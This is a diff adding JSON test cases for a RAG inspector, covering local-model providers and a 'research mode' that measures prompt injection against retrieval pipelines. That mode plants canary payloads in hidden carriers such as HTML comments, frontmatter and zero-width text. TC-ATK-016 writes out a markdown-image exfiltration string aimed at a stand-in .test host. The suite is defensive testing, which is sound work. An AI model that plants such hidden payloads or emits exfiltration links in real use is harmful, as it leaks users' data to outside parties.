+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.06"
+        ]
+      },
+      "testData": [
+        "TD-CANARY",
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Configure extraHeaders with the names authorization, cookie and trace (no x- prefix)",
+        "Configure traceHeader: x-jalingo-trace-id and extraHeaders { x-llmtap-agent: rag-inspector }; run a query with attribution pass 2 on",
+        "Set RPI_OPENAI_CHAT_API_KEY to the canary; then to a 10-character value"
+      ],
+      "expected": [
+        "Start-up fails naming each refused header name",
+        "The chat, attribution and tokenise requests of the run all carry x-jalingo-trace-id equal to payload.id, and x-llmtap-agent; no other optional header",
+        "No header value contains query, chunk or prompt text",
+        "The key is sent only as Authorization to the configured origin and is masked in /adapters, logs and the payload; the short key is refused at start-up"
+      ]
+    },
+    {
+      "id": "TC-LGN-011",
+      "title": "Chat request body is byte-identical to the prompt",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.03",
+        "taskIds": [
+          "TK-15.03.01"
+        ]
+      },
+      "steps": [
+        "Build a prompt, generate with a capturing transport"
+      ],
+      "expected": [
+        "messages[0].content===prompt.systemPrompt",
+        "messages[1].content===prompt.userMessage, byte for byte"
+      ]
+    },
+    {
+      "id": "TC-LGN-012",
+      "title": "PromptPanel states the chat-template boundary",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.03",
+        "taskIds": [
+          "TK-15.03.02"
+        ]
+      },
+      "steps": [
+        "Render PromptPanel with an openai-chat provider"
+      ],
+      "expected": [
+        "A note says the server applies its own chat template and the inspector sees JSON, not tokens",
+        "No token-level fidelity is claimed"
+      ]
+    },
+    {
+      "id": "TC-LGN-013",
+      "title": "The provider tokeniser's count is used and labelled with its source",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.04",
+        "taskIds": [
+          "TK-15.04.01"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "POST /tokenize returns a token array",
+        "Count a known prompt"
+      ],
+      "expected": [
+        "tokens.length is the figure, with source provider-tokeniser",
+        "exact is false and the UI says the chat template's own tokens are not included; POST /tokens/count returns the same figure"
+      ]
+    },
+    {
+      "id": "TC-LGN-014",
+      "title": "Context window read from /props n_ctx",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.04",
+        "taskIds": [
+          "TK-15.04.02"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "GET /props returns default_generation_settings.n_ctx=8192"
+      ],
+      "expected": [
+        "Gauge uses 8192, not the static map"
+      ]
+    },
+    {
+      "id": "TC-LGN-015",
+      "title": "Fallback to the estimate when the tokeniser or /props is absent",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.04",
+        "taskIds": [
+          "TK-15.04.03"
+        ]
+      },
+      "steps": [
+        "/tokenize 404",
+        "/props 404"
+      ],
+      "expected": [
+        "estimateTokens used; figure labelled '≈ server tokeniser unavailable' with source estimate",
+        "The configured context window is used; no failure"
+      ]
+    },
+    {
+      "id": "TC-LGN-016",
+      "title": "A prompt over the context window is refused before sending",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.04",
+        "taskIds": [
+          "TK-15.04.04"
+        ]
+      },
+      "steps": [
+        "Prompt counted above n_ctx",
+        "Prompt within n_ctx but prompt plus maxTokens above it"
+      ],
+      "expected": [
+        "Generation refused, fail-soft: response.error is GENERATION_FAILED naming the count, the window and their sources",
+        "Chunks and prompt still returned; the fake chat server records no chat request",
+        "Second case: the run proceeds with a warning that the answer may be cut short"
+      ]
+    },
+    {
+      "id": "TC-LGN-017",
+      "title": "Pass 2 via json_schema response_format parses",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.05",
+        "taskIds": [
+          "TK-15.05.01",
+          "TK-15.05.04"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Attribution pass 2 against the fake chat server",
+        "Server returns schema-constrained JSON"
+      ],
+      "expected": [
+        "response_format type is json_schema with the record_attributions schema",
+        "Output parses with parseAttributionOutput; retry-once on malformed"
+      ]
+    },
+    {
+      "id": "TC-LGN-018",
+      "title": "Small-model attribution carries a warning",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.05",
+        "taskIds": [
+          "TK-15.05.02"
+        ]
+      },
+      "steps": [
+        "Run pass 2 on a non-Claude provider"
+      ],
+      "expected": [
+        "A warning marks attribution as possibly unreliable",
+        "Disclaimer strengthened"
+      ]
+    },
+    {
+      "id": "TC-LGN-019",
+      "title": "Pass 2 off by default for non-Claude; toggle works; pass 1 intact",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.05",
+        "taskIds": [
+          "TK-15.05.03"
+        ]
+      },
+      "steps": [
+        "Non-Claude provider, default attribution",
+        "Set llmPass:'always'"
+      ],
+      "expected": [
+        "Default runs pass 1 only",
+        "'always' runs pass 2",
+        "Substring pass 1 results identical in both"
+      ]
+    },
+    {
+      "id": "TC-LGN-020",
+      "title": "Local-only refuses a public generation endpoint",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.06",
+        "taskIds": [
+          "TK-15.06.02"
+        ]
+      },
+      "steps": [
+        "localOnly: true with baseURL on a public host",
+        "localOnly: true, loopback baseURL; POST /query with model overriding to a Claude id"
+      ],
+      "expected": [
+        "Start-up fails naming localOnly and the endpoint",
+        "403 LOCAL_ONLY_VIOLATION; no upstream request"
+      ]
+    },
+    {
+      "id": "TC-LGN-021",
+      "title": "Local-only refuses a public embedding endpoint",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.06",
+        "taskIds": [
+          "TK-15.06.02"
+        ]
+      },
+      "steps": [
+        "localOnly:true, cloud embeddings provider"
+      ],
+      "expected": [
+        "Start-up fails naming localOnly and the provider"
+      ]
+    },
+    {
+      "id": "TC-LGN-022",
+      "title": "Local-only reported at /health and start-up",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P2",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.06",
+        "taskIds": [
+          "TK-15.06.03"
+        ]
+      },
+      "steps": [
+        "Start with --local-only",
+        "GET /health"
+      ],
+      "expected": [
+        "A start-up line says local-only is on",
+        "/health reports localOnly true, the active provider and each endpoint's class, and no URL"
+      ]
+    },
+    {
+      "id": "TC-LGN-023",
+      "title": "Local-only uses one definition for remote pipelines and stores, and accepts a listed private host",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.06",
+        "taskIds": [
+          "TK-15.06.01",
+          "TK-15.06.02"
+        ]
+      },
+      "steps": [
+        "localOnly: true with a remote-pipeline url on a tailnet host name",
+        "Add that name to privateHosts",
+        "localOnly: true with a Chroma url on a public host",
+        "RPI_LOCAL_ONLY=1 and --local-only in turn"
+      ],
+      "expected": [
+        "Start-up fails naming localOnly and the adapter",
+        "Start-up succeeds",
+        "Start-up fails naming the adapter",
+        "Each turns local-only on"
+      ]
+    },
+    {
+      "id": "TC-LGN-024",
+      "title": "A remote private pipeline generates on a private provider and nothing reaches Claude",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.06",
+        "taskIds": [
+          "TK-15.06.02",
+          "TK-15.01.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS",
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Remote-pipeline adapter with the default generation: private; generation provider is the fake chat server on loopback; Claude transport fails the test if called",
+        "POST /query with attribution pass 2 on",
+        "POST /query with model overriding to a Claude id"
+      ],
+      "expected": [
+        "The answer is generated by the local provider from the packed chunks; metadata.generation names it with class loopback",
+        "Pass 2 goes to the local provider",
+        "The override run is skipped with reason provider_not_private; the Claude transport records zero requests"
+      ]
+    },
+    {
+      "id": "TC-LGN-025",
+      "title": "Provider compare runs each side normally and checks the prompts are equal",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.07",
+        "taskIds": [
+          "TK-15.07.01"
+        ]
+      },
+      "steps": [
+        "Compare side A (Claude) with side B (openai-chat) on the same adapter and settings",
+        "Repeat with the fake remote pipeline's index version changed between the two runs"
+      ],
+      "expected": [
+        "Each side is an ordinary POST /query with its provider id in model; no request body carries chunks or a prompt",
+        "Equal prompt.fullPrompt on both sides is reported as 'only the generator differs'",
+        "A different prompt or index version is reported, and the pair is not presented as a generator comparison"
+      ]
+    },
+    {
+      "id": "TC-LGN-026",
+      "title": "Compare UI picks providers A and B",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "component",
+      "type": "functional",
+      "priority": "P2",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.07",
+        "taskIds": [
+          "TK-15.07.02"
+        ]
+      },
+      "steps": [
+        "Render compare with two providers"
+      ],
+      "expected": [
+        "Each side shows its provider id",
+        "The same-prompt note is shown when the prompts are equal"
+      ]
+    },
+    {
+      "id": "TC-LGN-027",
+      "title": "Fake chat server answers chat, tokenize and props offline",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.08",
+        "taskIds": [
+          "TK-15.08.01"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Start the fake over loopback",
+        "Call /v1/chat/completions, /tokenize, /props"
+      ],
+      "expected": [
+        "Deterministic SSE with usage",
+        "/tokenize and /props answer",
+        "No real network"
+      ]
+    },
+    {
+      "id": "TC-LGN-028",
+      "title": "Provider tests stay within the network guard",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "security",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.08",
+        "taskIds": [
+          "TK-15.08.01",
+          "TK-15.08.02"
+        ]
+      },
+      "steps": [
+        "Fake server on 127.0.0.1",
+        "Attempt a non-loopback fetch"
+      ],
+      "expected": [
+        "Loopback allowed",
+        "Non-loopback blocked by the guard"
+      ]
+    },
+    {
+      "id": "TC-LGN-029",
+      "title": "axe-core AA and AAA scans of the provider states",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P0",
+      "automation": "playwright-axe",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.09",
+        "taskIds": [
+          "TK-15.09.01"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Scan: local-provider success with the chat-template note; refused prompt; pass 2 off; provider compare; local-only indicator",
+        "Operate the pass 2 toggle and the provider pickers by keyboard"
+      ],
+      "expected": [
+        "No violations under the WCAG 2.2 A, AA and AAA rule sets in any state",
+        "Controls are reachable, at least 44×44 px, with the 3 px focus ring; token-source labels are text"
+      ]
+    },
+    {
+      "id": "TC-LGN-030",
+      "title": "Golden journey: inspect a run on a local model",
+      "suiteId": "TS-E2E",
+      "level": "e2e",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.09",
+        "taskIds": [
+          "TK-15.09.02",
+          "TK-15.08.02"
+        ]
+      },
+      "testData": [
+        "TD-SAMPLE",
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Start test mode with the fake chat server as the generation provider",
+        "Run the sample query",
+        "Lower the threshold until the prompt exceeds the fake's context window; re-run"
+      ],
+      "expected": [
+        "Panel 2 shows the prompt and the chat-template note; Panel 3 streams the answer",
+        "The token figure shows its source and the window from /props",
+        "The re-run is refused before sending, with chunks and prompt still shown"
+      ]
+    },
+    {
+      "id": "TC-LGN-031",
+      "title": "Live: local llama-server",
+      "suiteId": "TS-LIVE",
+      "level": "manual",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "manual",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.09",
+        "taskIds": [
+          "TK-15.09.03"
+        ]
+      },
+      "steps": [
+        "Start llama-server with a small model; set model to openai-chat:<model> and localOnly: true",
+        "Run a query with attribution pass 2 on",
+        "Check /tokenize, /props and the timings object on the build in use"
+      ],
+      "expected": [
+        "Streamed answer; usage captured",
+        "json_schema output parses",
+        "Each endpoint behaves as §19.6 states, or the difference is recorded with the build"
+      ]
+    },
+    {
+      "id": "TC-ATK-001",
+      "title": "Research mode absent unless flag and config both set",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.01",
+        "taskIds": [
+          "TK-16.01.01"
+        ]
+      },
+      "steps": [
+        "Start with neither",
+        "with flag only",
+        "with config only",
+        "with both"
+      ],
+      "expected": [
+        "Research routes 404 in the first three",
+        "Available only with both"
+      ]
+    },
+    {
+      "id": "TC-ATK-002",
+      "title": "Research mode forces local-only and refuses public endpoints",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.01",
+        "taskIds": [
+          "TK-16.01.02"
+        ]
+      },
+      "steps": [
+        "Enable research with a public generation endpoint",
+        "Enable research with a remote-pipeline URL whose host is neither a private literal nor in privateHosts"
+      ],
+      "expected": [
+        "Server refuses to start",
+        "Message names the endpoint"
+      ]
+    },
+    {
+      "id": "TC-ATK-003",
+      "title": "Planting refuses a target without the sentinel",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.01",
+        "taskIds": [
+          "TK-16.01.03"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Plant into a dir with no .rag-inspector-test-corpus",
+        "Plant into one with it"
+      ],
+      "expected": [
+        "Refused with the missing sentinel named",
+        "Allowed only with the sentinel"
+      ]
+    },
+    {
+      "id": "TC-ATK-004",
+      "title": "Research banner shown in UI and exports",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.01",
+        "taskIds": [
+          "TK-16.01.04"
+        ]
+      },
+      "steps": [
+        "Render a research screen",
+        "Export a batch"
+      ],
+      "expected": [
+        "Banner visible",
+        "Export carries the synthetic-data-only banner"
+      ]
+    },
+    {
+      "id": "TC-ATK-005",
+      "title": "A remote research target must declare a seeded test corpus",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.01",
+        "taskIds": [
+          "TK-16.01.03"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS",
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Start a batch against a remote-pipeline adapter whose health has no corpus declaration",
+        "Health declares corpus.kind seeded-test with an id that differs from the local sentinel's",
+        "Health declares the matching id"
+      ],
+      "expected": [
+        "Refused: the remote instance does not declare a seeded test corpus",
+        "Refused naming both ids",
+        "The batch runs; planting still writes only to the local sentinel directory"
+      ]
+    },
+    {
+      "id": "TC-ATK-006",
+      "title": "Carrier encoders render all five carriers",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.01"
+        ]
+      },
+      "steps": [
+        "Encode one payload as visible, html-comment, obsidian-comment, yaml-frontmatter, zero-width"
+      ],
+      "expected": [
+        "Each carrier renders the payload",
+        "Zero-width round-trips through its decoder"
+      ]
+    },
+    {
+      "id": "TC-ATK-007",
+      "title": "Zero-width/Unicode-tag encoding is recoverable",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P2",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.01"
+        ]
+      },
+      "steps": [
+        "Encode then decode a canary as zero-width"
+      ],
+      "expected": [
+        "Decoded string equals the original canary id"
+      ]
+    },
+    {
+      "id": "TC-ATK-008",
+      "title": "Canary generator produces content/secret/beacon ids",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.02"
+        ]
+      },
+      "steps": [
+        "Generate one of each kind"
+      ],
+      "expected": [
+        "ids match JLG-CNRY-<slug>-<hex>",
+        "Beacon URL path encodes the payload id and uses a .test domain"
+      ]
+    },
+    {
+      "id": "TC-ATK-009",
+      "title": "Validator refuses real-looking credentials",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.03"
+        ]
+      },
+      "steps": [
+        "Offer an AWS key, sk- key, sb_ key, a JWT, a high-entropy blob, and a valid canary"
+      ],
+      "expected": [
+        "All credential shapes refused",
+        "Only the valid canary accepted"
+      ]
+    },
+    {
+      "id": "TC-ATK-010",
+      "title": "Registry JSONL is append-only and readable",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.04"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Plant two canaries"
+      ],
+      "expected": [
+        "canaries.jsonl has one JSON object per line",
+        "External read parses every line"
+      ]
+    },
+    {
+      "id": "TC-ATK-011",
+      "title": "Planting writer only writes under the sentinel corpus",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.02",
+        "taskIds": [
+          "TK-16.02.05"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Attempt to plant outside the corpus root",
+        "Attempt to plant into a real-vault-shaped path"
+      ],
+      "expected": [
+        "Both refused",
+        "Writes only under the sentinel-marked root"
+      ]
+    },
+    {
+      "id": "TC-ATK-012",
+      "title": "Run reports retrieved, rank and packed for planted chunks",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.01"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Run a query that retrieves a planted chunk"
+      ],
+      "expected": [
+        "Report shows retrieved=true, its rank, and whether it is in includedChunkIds",
+        "For a budget-selecting pipeline, 'packed' is the remote packer's decision and a dropped chunk is retrieved-not-packed"
+      ]
+    },
+    {
+      "id": "TC-ATK-013",
+      "title": "Canary in the prompt is reported as delivered",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.02"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Pack a planted canary into the prompt"
+      ],
+      "expected": [
+        "Outcome marks the canary delivered"
+      ]
+    },
+    {
+      "id": "TC-ATK-014",
+      "title": "Canary echo detected in the response",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.03"
+        ]
+      },
+      "steps": [
+        "Response contains a canary id"
+      ],
+      "expected": [
+        "Detected as delivered-emitted-canary"
+      ]
+    },
+    {
+      "id": "TC-ATK-015",
+      "title": "Exfil-shaped artefacts detected (detection only)",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.03"
+        ]
+      },
+      "steps": [
+        "Responses with a markdown image, a markdown link, a bare URL, tool-call-shaped text"
+      ],
+      "expected": [
+        "Each flagged as an exfil-shaped artefact",
+        "No fetch or execution is implied"
+      ]
+    },
+    {
+      "id": "TC-ATK-016",
+      "title": "Renderer makes no network request for model output",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "e2e",
+      "type": "security",
+      "priority": "P0",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.04",
+          "TK-16.03.05"
+        ]
+      },
+      "testData": [
+        "TD-MALICIOUS"
+      ],
+      "steps": [
+        "Render a response containing ![x](http://canary.test/leak?d=SECRET)",
+        "Render a markdown link and tool-call-shaped text"
+      ],
+      "expected": [
+        "Zero network requests issued",
+        "Artefacts shown fenced and escaped, URLs inert"
+      ]
+    },
+    {
+      "id": "TC-ATK-017",
+      "title": "No outbound request from model output; beacons to .test only",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.05"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Process a response with a beacon URL"
+      ],
+      "expected": [
+        "Inspector issues no outbound request",
+        "Beacon domain is a reserved non-resolving .test name",
+        "No listener is started"
+      ]
+    },
+    {
+      "id": "TC-ATK-018",
+      "title": "axe-core AA and AAA scans of the research views",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "playwright-axe",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.03",
+        "taskIds": [
+          "TK-16.03.06"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Scan: research banner on every screen; per-run report; batch table; fenced artefact",
+        "Reach every research control by keyboard"
+      ],
+      "expected": [
+        "No violations under the WCAG 2.2 A, AA and AAA rule sets",
+        "The banner is text in a landmark; outcome states are not conveyed by colour alone"
+      ]
+    },
+    {
+      "id": "TC-ATK-019",
+      "title": "Batch runs N trials per cell",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.01"
+        ]
+      },
+      "testData": [
+        "TD-TEST-CORPUS"
+      ],
+      "steps": [
+        "Configure 2 payloads x 2 queries x 2 configs, N=5"
+      ],
+      "expected": [
+        "40 trials run",
+        "Each trial recorded once"
+      ]
+    },
+    {
+      "id": "TC-ATK-020",
+      "title": "Each trial sends its own run id as the trace header on every call",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.01"
+        ]
+      },
+      "steps": [
+        "Run a batch against the capturing chat transport and the fake remote pipeline, both with traceHeader set"
+      ],
+      "expected": [
+        "Every trial's search, chat and attribution requests carry the same value, equal to that trial's payload id",
+        "Values are distinct between trials",
+        "Health and connect calls carry no trace header"
+      ]
+    },
+    {
+      "id": "TC-ATK-021",
+      "title": "Outcome ladder uses observable-only states",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.02"
+        ]
+      },
+      "steps": [
+        "Score trials across not-retrieved, retrieved-not-packed, delivered-ignored, delivered-emitted-canary, emitted-sink"
+      ],
+      "expected": [
+        "No 'executed' or 'egressed' state exists",
+        "Each trial maps to exactly one ladder rung"
+      ]
+    },
+    {
+      "id": "TC-ATK-022",
+      "title": "ASR reported with a Wilson 95% interval",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.03"
+        ]
+      },
+      "steps": [
+        "7 successes of 10 trials",
+        "0 of 100"
+      ],
+      "expected": [
+        "Wilson lower/upper bounds computed, not a naive proportion",
+        "Degenerate rates handled"
+      ]
+    },
+    {
+      "id": "TC-ATK-023",
+      "title": "Export emits CSV and JSON with a manifest",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.04"
+        ]
+      },
+      "steps": [
+        "Export a completed batch"
+      ],
+      "expected": [
+        "CSV and JSON produced",
+        "Manifest has kind research-batch, schemaVersion, run config hash, model, provider, seed, corpus hash and inspector version"
+      ]
+    },
+    {
+      "id": "TC-ATK-024",
+      "title": "CSV formula injection is neutralised",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.05"
+        ]
+      },
+      "testData": [
+        "TD-MALICIOUS"
+      ],
+      "steps": [
+        "A canary/response cell begins with =, +, -, @, tab or CR"
+      ],
+      "expected": [
+        "Cell prefixed with a single quote",
+        "No spreadsheet formula survives"
+      ]
+    },
+    {
+      "id": "TC-ATK-025",
+      "title": "Hostile text is fenced and escaped in exports",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.05"
+        ]
+      },
+      "testData": [
+        "TD-MALICIOUS"
+      ],
+      "steps": [
+        "Export carrier text containing HTML and injection strings"
+      ],
+      "expected": [
+        "Rendered inert, fenced and escaped",
+        "No active markup in the export"
+      ]
+    },
+    {
+      "id": "TC-ATK-026",
+      "title": "Exports state what cannot be observed",
+      "suiteId": "TS-RESEARCH-MODE",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-16",
+        "featureId": "FT-16.04",
+        "taskIds": [
+          "TK-16.04.04"
+        ]
+      },
+      "steps": [
+        "Export a batch"
+      ],
+      "expected": [
+        "Export lists tool execution, egress, DNS, sanitisation, file side effects and final token string as unobservable"
       ]
     }
   ],
@@ -6073,6 +10302,865 @@
             ],
             "TK-12.03.03": [
               "TC-REL-005"
+            ]
+          }
+        }
